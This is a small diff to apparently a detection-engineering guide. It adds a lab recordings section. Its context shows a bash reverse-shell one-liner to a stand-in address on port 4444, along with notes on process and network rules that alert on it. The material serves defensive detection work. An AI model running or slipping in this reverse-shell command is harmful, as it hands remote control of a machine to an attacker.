@@ -232,6 +232,10 @@ timeout 3 bash -c 'bash -i >& /dev/tcp/192.0.2.10/4444 0>&1'
 
 The process rule should alert on the `/dev/tcp/` command line. The network rule alerts too if your sensor records attempts as well as completed connections.
 
+## Recordings in Labs
+
+<LabsRecordings tests="T1059.006-4" />
+
 ## Sigma rules on GitHub
 
 | Rule | Repository | Covers |
